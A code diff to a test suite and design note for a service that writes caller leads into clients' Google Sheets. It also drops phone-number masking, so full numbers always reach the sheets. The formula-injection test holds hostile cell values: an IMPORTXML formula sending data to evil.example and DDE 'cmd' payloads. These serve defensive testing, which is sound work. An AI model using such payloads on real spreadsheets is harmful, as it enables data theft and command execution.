@@ -14,7 +14,7 @@ it to the SAME definition of "we delivered a lead" rather than a second, diverge
 4. **A missing credential REFUSES rather than pretending.** There is no Google service
    account in this repo and no vendor SDK; what ships is the seam, a dev sink, and a
    refusal that is visible on the client's own delivery screen.
-5. **Hard rule 6.** A row carries a name and (on opt-in) a phone number. None of it
+5. **Hard rule 6.** A row carries a name and the full phone number (D-1179). None of it
    reaches a log line.
 6. **Hard rule 1.** The worker runs under the tenant's GUC and cannot see another
    tenant's endpoint or another tenant's delivery row.
@@ -339,7 +339,7 @@ def test_a_formula_in_a_callers_name_cannot_execute_in_the_clients_sheet() -> No
     RAW input option."""
     hostile = {
         "a": '=IMPORTXML("https://evil.example/?x="&A1,"//x")',
-        "b": "+919876500222",
+        "b": "+919876500222+cmd|' /C calc'!A0",
         "c": "-2+3+cmd|' /C calc'!A0",
         "d": "@SUM(A1:A9)",
         "e": "\tinjected",
@@ -348,7 +348,8 @@ def test_a_formula_in_a_callers_name_cannot_execute_in_the_clients_sheet() -> No
     for cell in row[:5]:
         assert cell.startswith("'"), f"{cell!r} would be evaluated by a spreadsheet"
     assert "IMPORTXML" in row[0], "the value is preserved, only disarmed"
-    assert row[1] == "'+919876500222", "and a phone number is still readable"
+    # A whole phone number is no formula, and is written as it is dialled (D-1179).
+    assert service.sheet_row({"b": CALLER_E164}, ("b",), uuid7())[0] == CALLER_E164
 
 
 # --------------------------------------------------------------------------------
@@ -396,37 +397,108 @@ async def test_an_inactive_sheet_is_never_enqueued() -> None:
         )
 
 
-async def test_a_phone_reaches_the_sheet_masked_unless_this_endpoint_opted_in() -> None:
-    """The per-endpoint opt-in is the SAME one the webhook path uses — masking happens
-    once, at the fan-out, because that is the last point that knows which endpoint a
-    payload is for."""
-    masked_tenant, _ = await _tenant_with_sheet()
-    raw_tenant, _ = await _tenant_with_sheet(mapping={"include_raw_phone": True})
-
-    for tenant_id in (masked_tenant, raw_tenant):
-        async with tenant_session(tenant_id) as session:
-            await service.enqueue_event(
-                session,
-                tenant_id=tenant_id,
-                event="lead.created",
-                data={"lead_id": "1", "phone": CALLER_E164},
+@pytest.mark.parametrize("mapping", [None, {"include_raw_phone": False}])
+async def test_a_sheet_always_gets_the_full_phone_number(
+    monkeypatch: pytest.MonkeyPatch, mapping: dict[str, Any] | None
+) -> None:
+    """D-1179: no option, from the fan-out to the cell. The apostrophe that disarms a formula
+    would be stored as part of the number, because the append is `RAW`."""
+    tenant_id, _ = await _tenant_with_sheet(mapping=mapping)
+    async with tenant_session(tenant_id) as session:
+        await service.enqueue_event(
+            session,
+            tenant_id=tenant_id,
+            event="lead.created",
+            data={"lead_id": "1", "phone": CALLER_E164},
+        )
+    async with untenanted_session() as session:
+        payload = (
+            await session.execute(
+                text(
+                    "SELECT payload FROM outbox_messages WHERE payload->>'tenant_id' = :t "
+                    "AND job = 'deliver_outbound_webhook'"
+                ),
+                {"t": str(tenant_id)},
             )
+        ).scalar_one()
 
-    async def _queued_phone(tenant_id: UUID) -> str:
-        async with untenanted_session() as session:
-            payload = (
-                await session.execute(
-                    text(
-                        "SELECT payload FROM outbox_messages WHERE payload->>'tenant_id' = :t "
-                        "AND job = 'deliver_outbound_webhook'"
-                    ),
-                    {"t": str(tenant_id)},
-                )
-            ).scalar_one()
-        return str(payload["data"]["phone"])
+    sink = _use(monkeypatch)
+    assert await deliver_outbound_webhook({"job_try": 1}, payload) == "delivered via sheets"
+    assert CALLER_E164 in sink.appends[0].values
 
-    assert CALLER_E164 not in await _queued_phone(masked_tenant)
-    assert await _queued_phone(raw_tenant) == CALLER_E164, "the opt-in is a real opt-in"
+
+@pytest.mark.parametrize("case", ["inbound", "outbound", "number_hidden"])
+async def test_a_finished_calls_row_carries_the_callers_number_and_name(
+    monkeypatch: pytest.MonkeyPatch, case: str
+) -> None:
+    """A call event names its caller only by id, so the row looks the person up. A forwarded
+    call that showed the business's own number is known only through its lead."""
+    business = "+914000000222"
+    tenant_id, endpoint_id = await _tenant_with_sheet(
+        events=("call.completed",), mapping=service.standard_sheet_mapping()
+    )
+    call_id, lead_id = uuid7(), uuid7()
+    async with tenant_session(tenant_id) as session:
+        agent_id = (await session.execute(text("SELECT id FROM agents LIMIT 1"))).scalar_one()
+        await session.execute(
+            text(
+                "INSERT INTO leads (id, tenant_id, agent_id, phone_e164, name, source, status, "
+                "data, schema_version, created_at, updated_at) VALUES (:id, :tid, :aid, :phone, "
+                "'Ravi Kumar', 'manual', 'new', '{}'::jsonb, 1, now(), now())"
+            ),
+            {"id": lead_id, "tid": tenant_id, "aid": agent_id, "phone": CALLER_E164},
+        )
+        await session.execute(
+            text(
+                "INSERT INTO calls (id, tenant_id, agent_id, lead_id, engine_call_id, direction, "
+                "status, from_e164, to_e164, caller_id_hidden, started_at, created_at, "
+                "updated_at) VALUES (:id, :tid, :aid, :lid, :ecid, :dir, 'completed', :from_e, "
+                ":to_e, :hidden, now(), now(), now())"
+            ),
+            {
+                "id": call_id,
+                "tid": tenant_id,
+                "aid": agent_id,
+                "lid": lead_id,
+                "ecid": f"c_{call_id.hex}",
+                "dir": "outbound" if case == "outbound" else "inbound",
+                "from_e": CALLER_E164 if case == "inbound" else business,
+                "to_e": CALLER_E164 if case == "outbound" else business,
+                "hidden": case == "number_hidden",
+            },
+        )
+
+    sink = _use(monkeypatch)
+    outcome = await deliver_outbound_webhook(
+        {"job_try": 1},
+        _job_payload(
+            tenant_id,
+            endpoint_id,
+            event="call.completed",
+            data={"call_id": str(call_id), "lead_id": str(lead_id), "duration_s": 61},
+            occurred_at="2026-12-22T20:15:00+00:00",
+        ),
+    )
+
+    assert outcome == "delivered via sheets"
+    row = dict(zip(sink.appends[0].header, sink.appends[0].values, strict=True))
+    assert (row["Phone"], row["Name"]) == (CALLER_E164, "Ravi Kumar")
+    assert row["What happened"] == "A finished call"
+    assert row["Time (IST)"] == "2026-12-23 01:45"
+    assert business not in sink.appends[0].values
+
+
+def test_every_event_shares_one_heading_row_and_loses_nothing_a_person_reads() -> None:
+    """One tab takes every event under one heading row, so the layout may not depend on the
+    event; and a field an event writes by default has a column in it."""
+    mapping = service.standard_sheet_mapping()
+    written = {name for name, _ in service.STANDARD_SHEET_LAYOUT}
+    instants = {"occurred_at", "completed_at", "changed_at", "recorded_at", "added_at"}
+    #: The stored outcome key beside its own label, and the Follow-up object of a missed call.
+    machine_only = {"business_outcome", "call_back"}
+    for event, layout in service.DEFAULT_SHEET_COLUMNS.items():
+        assert service.sheet_columns(event, mapping) == tuple(mapping["columns"])
+        assert set(layout) - written - instants - machine_only == set(), event
 
 
 def test_every_endpoint_kind_the_schema_allows_has_a_delivery_path() -> None:
